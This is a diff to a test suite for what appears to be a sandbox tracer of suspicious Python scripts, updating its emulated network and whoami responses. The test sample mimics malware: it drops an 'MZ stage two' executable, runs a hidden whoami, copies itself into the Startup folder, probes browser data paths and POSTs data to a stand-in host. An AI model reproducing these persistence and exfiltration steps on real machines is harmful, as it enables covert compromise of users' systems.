@@ -77,8 +77,7 @@ def test_program_that_lives_off_its_bundled_files(wm) -> None:  # noqa: F811
     assert any(n["url"] == "http://cdn-update.example.net/registro?id=2026-0187" for n in t["network"])
     assert any(b"inert DocuTraceX bundled agent" in p.read_bytes() for p in (wm / "t" / "dumps").iterdir())
     assert not [c for c in t.get("companions") or [] if "dtx" in c["name"]]
-    # no network: urlopen fails as it would, and the trace says where the script stopped
-    assert any("no network" in e["message"] and "in main" in e["message"] for e in t["errors"])
+    assert not t["errors"]                                          # the request is answered "200, empty": it goes on to its end
 
 
 SCRIPT = r'''
@@ -90,7 +89,7 @@ p = os.path.join(t, "update.exe")
 with open(p, "wb") as f:
     f.write(b"MZ stage two")
 assert os.path.getsize(p) == 12 and open(p.upper(), "rb").read(2) == b"MZ"
-assert subprocess.check_output(["cmd", "/c", "whoami"], creationflags=subprocess.CREATE_NO_WINDOW, text=True) == ""
+assert subprocess.check_output(["cmd", "/c", "whoami"], creationflags=subprocess.CREATE_NO_WINDOW, text=True) == "desktop-pc\\user\n"
 assert subprocess.Popen([p], stdout=subprocess.PIPE).communicate()[0] == b""
 shutil.copy(sys.executable, os.path.join(os.environ["APPDATA"], r"Microsoft\Windows\Start Menu\Programs\Startup", "svc.exe"))
 with tempfile.NamedTemporaryFile("w", suffix=".bat", delete=False) as f:
@@ -109,10 +108,9 @@ win32api.SetFileAttributes(p, 2)
 h = multiprocessing.Process(target=lambda: open(r"C:\Users\Public\hilo.txt", "w").write("x"))
 h.start(); h.join()
 import http.client
-try:
-    http.client.HTTPSConnection("api.example").request("POST", "/x", b"datos")
-except OSError:
-    pass
+c = http.client.HTTPSConnection("api.example")
+c.request("POST", "/x", b"datos")
+assert c.getresponse().status == 200
 threading.Thread(target=lambda: (time.sleep(1), open("tarde.txt", "w").write("x"))).start()
 raise ValueError("fin")
 '''
@@ -140,7 +138,7 @@ def test_the_windows_a_script_finds(tmp_path: Path) -> None:
         assert ("os.path.exists", r"C:\Users\user\AppData\Local\Navegador\Local State") in ev
         assert ("win32api.SetFileAttributes", tmp + r"\update.exe") in ev and ("time.sleep", "300 s") in ev
         assert ("open/write", r"C:\Users\Public\hilo.txt") in ev and ("open/write", "tarde.txt") in ev
-        assert ("http.client.request", "POST") in ev and ("subprocess", "cmd /c whoami") in ev
+        assert ("http.request", "POST") in ev and ("subprocess", "cmd /c whoami") in ev
         copy = next(e for e in d["events"] if e["api"] == "open/write" and e["args"][0].endswith("svc.exe"))
         assert copy["args"][1] == "a copy of itself"
         kept = {f["origin"].rsplit("\\", 1)[-1] for f in d["files"]}
